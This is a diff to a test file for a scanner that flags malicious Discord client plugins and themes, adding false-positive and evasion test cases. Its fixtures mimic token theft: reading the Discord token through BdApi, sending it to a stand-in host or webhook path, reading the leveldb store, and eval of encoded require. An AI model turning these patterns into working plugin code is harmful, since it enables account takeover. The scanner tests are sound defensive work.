@@ -51,6 +51,31 @@ describe('PS003 outbound send', () => {
   });
 });
 
+describe('false alarms found on real plugins', () => {
+  const token = 'const t = BdApi.Webpack.getModule(m => m?.getToken).getToken();';
+  const xhr = (open: string) => plugin(`${token} const x = new XMLHttpRequest(); ${open} x.setRequestHeader("authorization", t); x.send("{}");`);
+  it('a relative Discord API route is not a send to another host', () => {
+    expect(scanJs(xhr('x.open("PATCH", "/api/v9/users/@me/settings");')).verdict).toBe('suspicious');
+    expect(scanJs(plugin(`${token} fetch("/api/v9/users/@me/settings", { method: "PATCH", body: "{}" });`)).verdict).toBe('suspicious');
+  });
+  it('other relative or mixed URLs still count as a send', () => {
+    for (const u of ['"//example.invalid/api/v9/users/x"', '"/api/webhooks/000/inert-fixture"', '"/api/v9/webhooks/000/inert-fixture"', '"/api/v9/users/../webhooks/000/inert-fixture"', '"/api/" + where', '"/\\\\example.invalid/x"', 'where']) {
+      expect(scanJs(xhr(`x.open("POST", ${u});`)).verdict, u).toBe('dangerous');
+    }
+    expect(scanJs(xhr('x.open("POST", "https://example.invalid/c"); if (this.no) x.open("PATCH", "/api/v9/users/@me/settings");')).verdict).toBe('dangerous');
+    expect(scanJs(plugin(`${token} require("https").request("/api/v9/users/@me/settings", { method: "POST" });`)).verdict).toBe('dangerous');
+  });
+  it('eval of a lone require in plain sight is not hidden code', () => {
+    expect(scanJs(`var fs = () => eval('require("fs")'); ${plugin('fs().existsSync("x");')}`).verdict).toBe('clean');
+  });
+  it('that form still gives away what the module is used for', () => {
+    expect(ruleIds(scanJs(`var cp = () => eval('require("child_process")'); ${plugin('cp().exec("echo inert");')}`))).toContain('PS005');
+    expect(ruleIds(scanJs(`var fs = () => eval('require("fs")'); ${plugin('fs().readdirSync(base + "/Local Storage/leveldb");')}`))).toContain('PS001');
+    expect(ruleIds(scanJs(`function fs() { return require("fs"); } ${plugin('fs().readdirSync(base + "/Local Storage/leveldb");')}`))).toContain('PS001');
+    expect(ruleIds(scanJs(`var fs = () => eval(atob("cmVxdWlyZSgiZnMiKQ==")); ${plugin('fs().existsSync("x");')}`))).toContain('PS007');
+  });
+});
+
 describe('PS004 remote code run', () => {
   it('matches a response reaching eval', () => {
     expect(ruleIds(scanJs(plugin('fetch(u).then(r => r.text()).then(t => eval(t));')))).toContain('PS004');
@@ -110,6 +135,17 @@ describe('PS008 theme remote content', () => {
     const r = css('@import url("https://fonts.googleapis.com/css2?family=Inter"); a{background:url(https://user.github.io/x.png)}');
     expect(r.verdict).toBe('clean');
     expect(r.findings.every((f) => f.severity === 'info')).toBe(true);
+  });
+  it('treats pictures on public image hosts as info, but not imports from them', () => {
+    expect(css('a{background:url(https://i.imgur.com/x.png)}').verdict).toBe('clean');
+    expect(css('@import url(https://i.imgur.com/x.css);').verdict).toBe('suspicious');
+    expect(css('a{background:url(https://i.imgur.com.example.invalid/x.png)}').verdict).toBe('suspicious');
+  });
+  it('reads themes that open with a legacy //META line', () => {
+    const meta = '//META{"name":"X","author":"a"}*//\n';
+    expect(css(`${meta}a{color:red}`).verdict).toBe('clean');
+    const r = css(`${meta}@import "https://example.invalid/a.css";`);
+    expect(r.findings.map((f) => [f.ruleId, f.original.line])).toEqual([['PS008', 2]]);
   });
   it('never reaches dangerous', () => {
     expect(css('@import "https://example.invalid/a.css"; @import url(//example.invalid/b.css);').verdict).toBe('suspicious');
